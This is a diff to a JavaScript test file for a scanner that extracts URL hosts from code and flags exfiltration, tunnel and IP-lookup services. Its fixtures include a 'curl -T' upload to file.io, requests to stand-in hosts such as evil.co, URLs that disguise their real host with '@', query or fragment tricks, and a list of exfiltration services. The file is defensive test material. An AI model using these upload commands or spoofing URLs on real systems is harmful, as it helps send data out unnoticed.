@@ -18,8 +18,9 @@ test('a script names the hosts of the URLs in its strings, each with the line it
     { 'api.stripe.com': 1, 'stream.example.io': 2, 'cdn.jsdelivr.net': 3 }, 'any case, in any quote, a template\'s too')
   assert.deepEqual(hosts('lib/a.js', 'get("http://45.12.3.9:8080/p")\nget("https://user:pw@evil.co/x")\nget("ftp://files.host.net/x")\nget("https://EVIL.co/again")\n'),
     { '45.12.3.9': 1, 'evil.co': 2, 'files.host.net': 3 }, 'an address, a user\'s name and port aside; each host once')
-  assert.deepEqual(['me', 'evil.dev?', 'evil.dev#', 'evil.dev\\\\'].map(user => 'github.com' in hosts('lib/a.js', `get("https://${user}@github.com/org/repo/issues")\n`)), [true, false, false, false],
-    'GitHub\'s own only where a request goes to it')
+  assert.deepEqual(['me', 'evil.dev\\\\.'].map(user => 'github.com' in hosts('lib/a.js', `get("https://${user}@github.com/org/repo/issues")\n`)), [true, false], 'GitHub\'s own only where a request goes to it')
+  assert.deepEqual(hosts('lib/a.js', 'get("https://one.dev?to=me@nodejs.org")\nget("https://two.dev#@nodejs.org")\nget("https://three.dev\\\\@nodejs.org/x")\nget("https://a\\x65@four.dev?at=@nodejs.org")\n'),
+    { 'one.dev': 1, 'two.dev': 2, 'three.dev': 3, 'four.dev': 4 }, 'the one a request goes to, whatever its query, fragment or path holds')
   assert.deepEqual(hosts('bin/cli', '#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a script node runs by its hashbang')
   assert.deepEqual(hosts('bin/cli', '\uFEFF#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a byte order mark before it')
   assert.deepEqual(hosts('lib/a.js', 'if (/^https:\\/\\/api\\.evil\\.co\\//.test(url)) send(url)\nif (/^https?:\\/\\/other\\.co/.test(url)) send(url)\n'),
@@ -77,9 +78,9 @@ test('request catchers and out-of-band hosts, services that could be fine, and I
     ['Remote', ['paste-ee', 'transfer-sh', 'file-io', '0x0', 'ngrok', 'localtunnel', 'cloudflare-tunnel', 'serveo', 'pipedream-api']],
     ['IP lookup', ['ipify', 'ifconfig-me', 'icanhazip', 'ip-api', 'ipapi', 'checkip']],
   ], 'Pipedream\'s endpoints catch what is sent; its own API could be fine')
-  assert.deepEqual(exfiltration('lib/u.js', 'up("https://me@transfer.sh/x")\nup("https://file.io:443/x")\nup("//transfer.sh/y")\ncurl -T f https://file.io\nhttps://transfer.sh/z\n'),
-    { 'transfer-sh': [1, 3, 5], 'file-io': [2, 4] }, 'the host after a user, or before a port, of a URL without a scheme, or after a blank or the text\'s start')
-  for (const lookalike of ['scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")',
+  assert.deepEqual(exfiltration('lib/u.js', 'up("https://me@transfer.sh/x")\nup("https://file.io:443/x")\nup("//transfer.sh/y")\ncurl -T f https://file.io\nhttps://transfer.sh/z\nup("https://file.io:443?to=me@example.com")\n'),
+    { 'transfer-sh': [1, 3, 5], 'file-io': [2, 4, 6] }, 'the host after a user, or before a port, of a URL without a scheme, or after a blank or the text\'s start')
+  for (const lookalike of ['scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")', 'up("https://example.com?to=me@transfer.sh")',
     'get("https://example.com/assets//transfer.sh/readme")', 'get("https:\\/\\/example.com\\/a\\/\\/file.io")', '//transfer.sh for uploads',
     'get("https://example.com/path://transfer.sh/readme")', 'get("https://example.com/xhttps://file.io")', 'get("https://example.com/http://transfer.sh/readme")',
     'get("https:\\/\\/example.com\\/https:\\/\\/file.io")', 'go("https://ngrok.com/docs")', 'go("https://notpaste.ee")',
